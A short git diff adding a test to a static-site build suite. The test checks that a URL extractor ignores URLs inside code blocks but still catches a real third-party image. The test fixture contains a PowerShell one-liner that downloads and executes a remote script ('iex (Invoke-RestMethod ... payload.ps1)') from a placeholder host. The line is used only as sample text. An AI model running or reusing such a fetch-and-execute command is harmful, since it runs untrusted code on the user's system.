@@ -6,6 +6,7 @@ import { parse as parseYaml } from "yaml"
 import {
   buildSite,
   listArtifacts,
+  externalResourceUrls,
   readTextArtifacts,
   repoRoot,
   siteBaseUrl,
@@ -168,6 +169,15 @@ describe("站点骨架：构建产物", () => {
       [],
       "产物仍在请求第三方资源",
     )
+  })
+
+  test("代码块里的 URL 不算第三方请求，真实 img 仍会被抓到", () => {
+    const html =
+      `<pre><code>iex (Invoke-RestMethod -Uri 'https://third-party.example/payload.ps1')</code></pre>` +
+      `<p><img src="https://cdn.third-party.example/x.png"></p>`
+    assert.deepEqual(externalResourceUrls(html, { kind: "html" }), [
+      "https://cdn.third-party.example/x.png",
+    ])
   })
 
   test("第三方库改为自托管，且本地文件齐全", async () => {
